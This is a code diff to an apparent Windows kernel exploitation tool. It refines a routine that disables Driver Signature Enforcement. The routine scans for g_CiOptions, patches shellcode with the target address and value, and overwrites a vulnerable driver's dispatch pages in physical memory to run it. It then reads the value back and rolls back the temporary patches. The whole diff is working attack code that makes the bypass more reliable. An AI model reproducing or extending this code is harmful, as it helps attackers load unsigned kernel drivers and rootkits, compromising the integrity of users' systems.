@@ -362,7 +362,15 @@ NTSTATUS KDUQueryCiEnabled(
 
     *ResolvedAddress = 0;
 
-    for (c = 0; c < SizeOfImage - sizeof(DWORD); c++) {
+    //
+    // The pattern is a DWORD followed by a DWORD displacement, so the image
+    // must be large enough for both. Without this check the loop bound
+    // SizeOfImage - sizeof(DWORD) would underflow for tiny images.
+    //
+    if (SizeOfImage < (sizeof(DWORD) * 2))
+        return STATUS_INVALID_IMAGE_FORMAT;
+
+    for (c = 0; c <= (SizeOfImage - (sizeof(DWORD) * 2)); c++) {
         if (*(PDWORD)((PBYTE)ImageMappedBase + c) == 0x1d8806eb) {
             rel = *(PLONG)((PBYTE)ImageMappedBase + c + 4);
             *ResolvedAddress = ImageLoadedBase + c + 8 + rel;
@@ -814,9 +822,10 @@ BOOL KDUControlDSE2(
     //
     // Validate shell size.
     //
-    // 0xC offset + sizeof(ULONG_PTR)
+    // 0x2 offset + sizeof(ULONG_PTR) holds the address, 0xC offset +
+    // sizeof(ULONG) holds the value.
     //
-    if (shellSize < 20) {
+    if (shellSize < 16) {
         supPrintfEvent(kduEventError, 
             "[!] Shellcode too small for required patch offsets (size=0x%llX)\r\n", shellSize);
         return FALSE;
@@ -836,7 +845,7 @@ BOOL KDUControlDSE2(
     RtlCopyMemory(shellBuffer, BaseShellDSEFix, shellSize);
 
     *(PULONG_PTR)&shellBuffer[0x2] = Address;
-    *(PULONG_PTR)&shellBuffer[0xC] = DSEValue;
+    *(PULONG)&shellBuffer[0xC] = DSEValue;
 
     printf_s("[+] DSE flags (0x%p) new value to be written: %lX\r\n",
         (PVOID)Address,
@@ -866,6 +875,8 @@ BOOL KDUControlDSE2(
     }
     else {
 
+        RtlSecureZeroMemory(&enumParams, sizeof(enumParams));
+
         enumParams.DispatchHandlerOffset = vi.DispatchOffset;
         enumParams.DispatchHandlerPageOffset = vi.DispatchPageOffset;
         enumParams.JmpAddress = vi.JumpValue;
@@ -882,26 +893,92 @@ BOOL KDUControlDSE2(
         enumParams.pvPayload = shellBuffer;
         enumParams.cbPayload = (ULONG)shellSize;
 
-        supPrintfEvent(kduEventInformation,
-            "[+] Looking for %ws driver dispatch memory pages, please wait\r\n", victimProv->Name);
+        if (!KDUpPhysPatchesAlloc(&enumParams)) {
 
-        if (supEnumeratePhysicalMemory(KDUPagePatchCallback, &enumParams)) {
+            supPrintfEvent(kduEventError,
+                "[!] Cannot allocate physical patch archive, abort\r\n");
 
-            printf_s("[+] Number of pages found: %llu, modified: %llu\r\n",
-                enumParams.ccPagesFound,
-                enumParams.ccPagesModified);
-
-            //
-            // Run shellcode.
-            //
-            VpExecutePayload(victimProv, &victimDeviceHandle);
+        }
+        else {
 
             supPrintfEvent(kduEventInformation,
-                "[+] DSE patch executed successfully\r\n");
+                "[+] Looking for %ws driver dispatch memory pages, please wait\r\n", victimProv->Name);
 
-            bResult = TRUE;
+            if (supEnumeratePhysicalMemory(KDUPagePatchCallback, &enumParams)) {
+
+                printf_s("[+] Number of pages found: %llu, modified: %llu\r\n",
+                    enumParams.ccPagesFound,
+                    enumParams.ccPagesModified);
+
+                if (enumParams.bPatchFailed || enumParams.ccPagesModified == 0) {
+
+                    supPrintfEvent(kduEventError,
+                        "[!] DSE patch was not applied (found %llu, modified %llu)\r\n",
+                        enumParams.ccPagesFound,
+                        enumParams.ccPagesModified);
+
+                }
+                else {
+
+                    ULONG currentValue = 0;
+                    BOOL bVerified = FALSE;
+
+                    //
+                    // Run shellcode.
+                    //
+                    VpExecutePayload(victimProv, &victimDeviceHandle);
+
+                    //
+                    // Do not trust the enumeration result: verify that the new
+                    // value is actually present in g_CiOptions.
+                    //
+                    if (Context->Provider->Callbacks.ReadKernelVM) {
+
+                        Sleep(250);
+
+                        if (Context->Provider->Callbacks.ReadKernelVM(
+                            Context->DeviceHandle,
+                            Address,
+                            &currentValue,
+                            sizeof(currentValue)))
+                        {
+                            bVerified = (currentValue == DSEValue);
+                        }
+                    }
+                    else {
+                        supPrintfEvent(kduEventWarning,
+                            "[~] Provider has no kernel read primitive, cannot verify DSE value\r\n");
+                        bVerified = TRUE;
+                    }
+
+                    if (bVerified) {
+
+                        supPrintfEvent(kduEventInformation,
+                            "[+] DSE patch executed and verified\r\n");
+
+                        bResult = TRUE;
+                    }
+                    else {
+                        supPrintfEvent(kduEventError,
+                            "[!] DSE value readback mismatch (expected 0x%lX, got 0x%lX)\r\n",
+                            DSEValue,
+                            currentValue);
+                    }
+                }
+
+                //
+                // Remove the temporary victim patch; the CI value change itself
+                // lives in g_CiOptions and is not affected.
+                //
+                KDURollbackPhysPatches(&enumParams);
+            }
+            else {
+                supPrintfEvent(kduEventError, "[!] Failed to enumerate physical memory.\r\n");
+                KDURollbackPhysPatches(&enumParams);
+            }
+
+            KDUpPhysPatchesFree(&enumParams);
         }
-
     }
 
     //
